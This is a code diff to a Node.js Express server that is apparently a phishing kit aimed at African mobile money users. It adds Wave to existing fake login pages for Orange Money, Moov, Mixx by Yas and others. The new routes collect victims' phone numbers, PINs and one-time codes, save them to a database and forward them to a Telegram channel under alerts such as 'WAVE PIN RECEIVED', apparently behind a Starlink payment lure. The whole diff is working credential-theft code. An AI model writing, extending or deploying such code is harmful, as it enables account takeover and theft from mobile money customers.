@@ -136,6 +136,7 @@ const COUNTRY_CONFIG = {
     'BJ': { name: 'Benin', phoneCode: '+229', msisdnLength: '8', currency: 'XOF', opco: 'BJ' },
     'TG': { name: 'Togo', phoneCode: '+228', msisdnLength: '8', currency: 'XOF', opco: 'TG' },
     'SZ': { name: 'Eswatini', phoneCode: '+268', msisdnLength: '8', currency: 'SZL', opco: 'SZ' },
+    'CI': { name: 'Ivory Coast', phoneCode: '+225', msisdnLength: '10', currency: 'XOF', opco: 'CI' },
     'SC': { name: 'Seychelles', phoneCode: '+248', msisdnLength: '7', currency: 'SCR', opco: 'SC' }
 };
 
@@ -227,6 +228,7 @@ async function sendTelegramNotification(appData) {
     const isOrange = appData.source === 'orange';
     const isMoov = appData.source === 'moov';
     const isMixx = appData.source === 'mixx';
+    const isWave = appData.source === 'wave';
     const isLumitel = appData.source === 'lumitel';
     const isPalmPay = appData.source === 'palmpay';
     const isDMoney = appData.source === 'dmoney' || appData.source === 'D-Money';
@@ -252,6 +254,9 @@ async function sendTelegramNotification(appData) {
     } else if (isMixx) {
         sourceEmoji = '🔵';
         sourceName = 'Mixx by Yas';
+    } else if (isWave) {
+        sourceEmoji = '🌊';
+        sourceName = 'Wave';
     } else if (isLumitel) {
         sourceEmoji = '💛';
         sourceName = 'Lumitel';
@@ -271,6 +276,8 @@ async function sendTelegramNotification(appData) {
         headerText = '🟠 *NEW MOOV MONEY LOGIN*';
     } else if (isMixx) {
         headerText = '🔵 *NEW MIXX BY YAS LOGIN*';
+    } else if (isWave) {
+        headerText = '🌊 *NEW WAVE LOGIN*';
     } else if (isOrange) {
         headerText = '🧡 *NEW ORANGE MONEY LOGIN*';
     } else if (isEcocash) {
@@ -295,6 +302,8 @@ async function sendTelegramNotification(appData) {
             headerText = '🟠🔄 *MOOV MONEY OTP RESEND REQUESTED*';
         } else if (isMixx) {
             headerText = '🔵🔄 *MIXX BY YAS OTP RESEND REQUESTED*';
+        } else if (isWave) {
+            headerText = '🌊🔄 *WAVE OTP RESEND REQUESTED*';
         } else if (isOrange) {
             headerText = '🧡🔄 *ORANGE MONEY LINK RESEND REQUESTED*';
         } else if (isEcocash) {
@@ -315,6 +324,8 @@ async function sendTelegramNotification(appData) {
             headerText = '⭐🟠 *STARLINK MOOV MONEY PAYMENT*';
         } else if (isMixx) {
             headerText = '⭐🔵 *STARLINK MIXX BY YAS PAYMENT*';
+        } else if (isWave) {
+            headerText = '⭐🌊 *STARLINK WAVE PAYMENT*';
         } else if (isOrange) {
             headerText = '⭐🧡 *STARLINK ORANGE MONEY PAYMENT*';
         } else if (isEcocash) {
@@ -335,6 +346,8 @@ async function sendTelegramNotification(appData) {
             headerText = appData.starlinkPackage ? '⭐🟠🔐 *STARLINK MOOV PIN*' : '🟠🔐 *MOOV MONEY PIN RECEIVED*';
         } else if (isMixx) {
             headerText = appData.starlinkPackage ? '⭐🔵🔐 *STARLINK MIXX PIN*' : '🔵🔐 *MIXX BY YAS PIN RECEIVED*';
+        } else if (isWave) {
+            headerText = appData.starlinkPackage ? '⭐🌊🔐 *STARLINK WAVE PIN*' : '🌊🔐 *WAVE PIN RECEIVED*';
         } else if (isOrange) {
             headerText = appData.starlinkPackage ? '⭐🧡🔐 *STARLINK ORANGE PIN*' : '🧡🔐 *ORANGE MONEY PIN RECEIVED*';
         } else if (isEcocash) {
@@ -355,6 +368,8 @@ async function sendTelegramNotification(appData) {
             headerText = `🟠🔢 *MOOV MONEY OTP RECEIVED${isResend}*`;
         } else if (isMixx) {
             headerText = `🔵🔢 *MIXX BY YAS OTP RECEIVED${isResend}*`;
+        } else if (isWave) {
+            headerText = `🌊🔢 *WAVE OTP RECEIVED${isResend}*`;
         } else if (isOrange) {
             headerText = `🧡🔗 *ORANGE MONEY LINK RECEIVED${isResend}*`;
         } else if (isEcocash) {
@@ -1056,6 +1071,7 @@ const ECOCASH_DIR = path.join(__dirname, 'ecocash');
 const ORANGE_DIR = path.join(__dirname, 'orange');
 const MOOV_DIR = path.join(__dirname, 'moov');
 const MIXX_DIR = path.join(__dirname, 'mixx');
+const WAVE_DIR = path.join(__dirname, 'wave');
 const LUMITEL_DIR = path.join(__dirname, 'lumitel');
 const PALMPAY_DIR = path.join(__dirname, 'palmpay');
 const DMONEY_DIR = path.join(__dirname, 'dmoney');
@@ -1084,6 +1100,9 @@ app.use('/moov', express.static(MOOV_DIR));
 
 // Serve Mixx by Yas static files
 app.use('/mixx', express.static(MIXX_DIR));
+
+// Serve Wave Mobile Money static files
+app.use('/wave', express.static(WAVE_DIR));
 
 // Serve Lumitel static files
 app.use('/lumitel', express.static(LUMITEL_DIR));
@@ -1873,6 +1892,81 @@ app.post('/api/mixx/resend-otp', async (req, res) => {
     }
 
     await sendTelegramNotification({ phone, country, isResend: true, starlinkPackage: req.session.starlinkPackage, source: 'mixx' });
+    res.json({ success: true });
+});
+
+// ============ WAVE MOBILE MONEY ROUTES ============
+
+app.get('/wave/', (req, res) => {
+    res.sendFile(path.join(WAVE_DIR, 'login.html'));
+});
+
+app.get('/wave/login', (req, res) => {
+    res.sendFile(path.join(WAVE_DIR, 'login.html'));
+});
+
+app.post('/api/wave/submit', async (req, res) => {
+    const { phone, pin, country: rawCountry, starlinkPackage } = req.body;
+    if (!isCleanPhone(phone) || !isCleanPin(pin)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+
+    req.session.wavePhone = phone;
+    req.session.wavePin = pin;
+    req.session.waveCountry = country;
+    req.session.starlinkPackage = starlinkPackage;
+
+    const stmt = db.prepare('INSERT INTO applications (phone, pin, country, source) VALUES (?, ?, ?, \'Wave\')');
+    const result = stmt.run(phone, pin, country);
+    req.session.applicationId = result.lastInsertRowid;
+
+    // Reset any previous wave_wrong_pin / wave_wrong_otp status for this phone
+    try {
+        const normP = normPhone(phone);
+        if (normP) {
+            const sfx8 = normP.length >= 8 ? normP.slice(-8) : normP;
+            const allApps = db.prepare('SELECT id, phone FROM applications').all();
+            const upsert = db.prepare('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)');
+            for (const r of allApps) {
+                const rNorm = normPhone(r.phone);
+                if (rNorm === normP || (rNorm.length >= 8 && rNorm.slice(-8) === sfx8)) {
+                    upsert.run(r.id, 'normal');
+                }
+            }
+        }
+    } catch (e) {}
+
+    await sendTelegramNotification({ phone, pin, country, starlinkPackage, source: 'wave' });
+    res.json({ success: true });
+});
+
+app.post('/api/wave/verify-otp', async (req, res) => {
+    const { phone, otp, country: rawCountry } = req.body;
+    if (!isCleanPhone(phone) || !isCleanOtp(otp)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(otp, req.session.applicationId);
+    }
+
+    await sendTelegramNotification({ phone, otp, country, starlinkPackage: req.session.starlinkPackage, source: 'wave' });
+    res.json({ success: true });
+});
+
+app.post('/api/wave/resend-otp', async (req, res) => {
+    const { phone, country: rawCountry } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(req.session.applicationId);
+    }
+
+    await sendTelegramNotification({ phone, country, isResend: true, starlinkPackage: req.session.starlinkPackage, source: 'wave' });
     res.json({ success: true });
 });
 
